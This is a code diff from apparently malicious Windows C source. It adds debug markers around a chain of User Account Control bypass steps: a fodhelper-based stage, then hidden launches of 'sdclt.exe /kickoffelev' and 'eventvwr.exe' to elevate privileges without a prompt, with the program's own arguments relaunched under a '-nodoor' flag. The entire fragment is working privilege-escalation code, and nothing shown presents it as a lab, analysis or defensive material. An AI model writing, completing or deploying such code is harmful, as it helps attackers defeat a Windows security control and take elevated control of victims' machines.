@@ -853,10 +853,10 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
           WCHAR args[1024]; args[0] = 0;
           for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
           lstrcatW(args, L" -nodoor");
-          _fodhelper_stage(slf, args);
+          _mk("FOD"); _fodhelper_stage(slf, args); _mk("FODOK");
           { STARTUPINFOW s2; ZeroMemory(&s2, sizeof(s2)); s2.cb = sizeof(s2); PROCESS_INFORMATION p2;
             WCHAR c2[64]; lstrcpyW(c2, L"sdclt.exe /kickoffelev");
-            if (CreateProcessW(0, c2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s2, &p2)) { CloseHandle(p2.hThread); CloseHandle(p2.hProcess); } }
+            if (CreateProcessW(0, c2, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s2, &p2)) { CloseHandle(p2.hThread); CloseHandle(p2.hProcess); } } _mk("D2");
           { STARTUPINFOW s3; ZeroMemory(&s3, sizeof(s3)); s3.cb = sizeof(s3); PROCESS_INFORMATION p3;
             WCHAR c3[32]; lstrcpyW(c3, L"eventvwr.exe");
             if (CreateProcessW(0, c3, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s3, &p3)) { CloseHandle(p3.hThread); CloseHandle(p3.hProcess); } }
